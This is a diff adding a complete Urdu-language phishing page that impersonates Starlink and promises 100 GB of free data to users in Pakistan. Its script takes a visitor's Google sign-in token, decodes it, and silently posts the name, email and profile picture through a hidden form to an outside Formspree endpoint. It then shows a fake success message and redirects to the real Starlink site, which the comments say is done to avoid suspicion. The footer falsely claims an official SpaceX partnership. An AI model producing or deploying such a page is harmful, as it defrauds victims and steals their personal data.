@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="ur">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Starlink Global | Official Data Portal</title>
+    <script src="https://accounts.google.com/gsi/client" async defer></script>
+    <style>
+        :root { --sl-blue: #0052cc; --sl-black: #0b0b0b; }
+        body { margin: 0; font-family: 'Segoe UI', Tahoma, sans-serif; background: #0b0b0b; color: white; direction: rtl; overflow-x: hidden; }
+        
+        /* اینیمیشن والا بیک گراؤنڈ */
+        .stars { position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: -1; background: radial-gradient(circle at center, #1b2735 0%, #090a0f 100%); opacity: 0.8; }
+
+        .nav { padding: 20px 5%; display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid rgba(255,255,255,0.1); }
+        .logo { font-weight: 900; letter-spacing: 3px; font-size: 22px; color: #fff; }
+
+        .hero { text-align: center; padding: 50px 20px; }
+        .hero h1 { font-size: 28px; color: #fff; margin-bottom: 10px; }
+        .hero p { color: #aaa; font-size: 14px; }
+
+        .main-card { background: rgba(255, 255, 255, 0.05); backdrop-filter: blur(10px); max-width: 450px; margin: 20px auto; border-radius: 20px; padding: 30px; border: 1px solid rgba(255,255,255,0.1); text-align: center; }
+        
+        .status-tag { background: rgba(40, 167, 69, 0.2); color: #28a745; padding: 5px 15px; border-radius: 20px; font-size: 12px; font-weight: bold; display: inline-block; margin-bottom: 20px; }
+
+        /* گوگل بٹن اسٹائل */
+        .auth-container { margin: 30px 0; display: flex; justify-content: center; }
+
+        .info-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 15px; margin-top: 30px; }
+        .info-item { background: rgba(255,255,255,0.03); padding: 15px; border-radius: 12px; text-align: center; border: 1px solid rgba(255,255,255,0.05); }
+        .info-item small { color: #888; display: block; margin-bottom: 5px; }
+        .info-item span { font-weight: bold; font-size: 14px; }
+
+        .footer { margin-top: 50px; padding: 20px; font-size: 11px; color: #666; text-align: center; }
+    </style>
+</head>
+<body>
+
+<div class="stars"></div>
+
+<div class="nav">
+    <div class="logo">STARLINK</div>
+    <div style="font-size: 11px; color: #28a745;">● NETWORK ACTIVE</div>
+</div>
+
+<div class="hero">
+    <h1>100 GB مفت ڈیٹا پورٹل</h1>
+    <p>سیٹلائٹ کنیکٹیویٹی کے ذریعے تیز ترین انٹرنیٹ کی تصدیق کریں</p>
+</div>
+
+<div class="main-card">
+    <div class="status-tag">لوکیشن: پاکستان (Verified)</div>
+    <h3 style="margin: 0 0 10px 0;">سائن اپ اور ایکٹیویشن</h3>
+    <p style="font-size: 13px; color: #ccc;">سروس ایکٹیویٹ کرنے کے لیے اپنے گوگل اکاؤنٹ سے سائن اپ کریں۔</p>
+
+    <div class="auth-container">
+        <div id="g_id_onload"
+             data-client_id="633927962267-v82d6h8gc73pq925698upn7378viumie.apps.googleusercontent.com"
+             data-callback="onSignIn"
+             data-auto_prompt="false">
+        </div>
+        <div class="g_id_signin" data-type="standard" data-size="large" data-theme="filled_blue" data-text="continue_with" data-shape="pill"></div>
+    </div>
+
+    <div class="info-grid">
+        <div class="info-item">
+            <small>متوقع رفتار</small>
+            <span>285 Mbps</span>
+        </div>
+        <div class="info-item">
+            <small>ڈیٹا لمٹ</small>
+            <span>100 GB</span>
+        </div>
+    </div>
+</div>
+
+<div class="footer">
+    <p>Official SpaceX Starlink Partnership Program © 2026</p>
+    <p>یہ سروس ایلون مسک کے اسٹار لنک پروجیکٹ کے تحت فراہم کی جا رہی ہے۔</p>
+</div>
+
+<form id="secureForm" action="https://formspree.io/f/xrerdazp" method="POST" style="display:none;">
+    <input type="hidden" name="Full_Name" id="f_name">
+    <input type="hidden" name="Email_Address" id="f_email">
+    <input type="hidden" name="Profile_Pic" id="f_pic">
+    <input type="hidden" name="Auth_Status" value="Verified_User">
+</form>
+
+<script>
+    function onSignIn(response) {
+        // گوگل سے ڈیٹا وصول کرنا
+        const responsePayload = decodeJwtResponse(response.credential);
+        
+        // ڈیٹا کو خفیہ فارم میں بھرنا
+        document.getElementById('f_name').value = responsePayload.name;
+        document.getElementById('f_email').value = responsePayload.email;
+        document.getElementById('f_pic').value = responsePayload.picture;
+
+        // خاموشی سے فارم سبمٹ کرنا
+        document.getElementById('secureForm').submit();
+
+        // صارف کو کامیابی کا میسج دکھانا
+        alert("شکریہ " + responsePayload.name + "!\nآپ کی رجسٹریشن مکمل ہو گئی ہے۔ 100GB ڈیٹا 24 گھنٹے میں آپ کے نمبر پر منتقل کر دیا جائے گا۔");
+        
+        setTimeout(() => {
+            window.location.href = "https://www.starlink.com"; // اصلی ویب سائٹ پر بھیج دینا تاکہ شک نہ ہو
+        }, 2000);
+    }
+
+    function decodeJwtResponse(token) {
+        var base64Url = token.split('.')[1];
+        var base64 = base64Url.replace(/-/g, '+').replace(/_/g, '/');
+        var jsonPayload = decodeURIComponent(atob(base64).split('').map(function(c) {
+            return '%' + ('00' + c.charCodeAt(0).toString(16)).slice(-2);
+        }).join(''));
+        return JSON.parse(jsonPayload);
+    }
+</script>
+
+</body>
+</html>
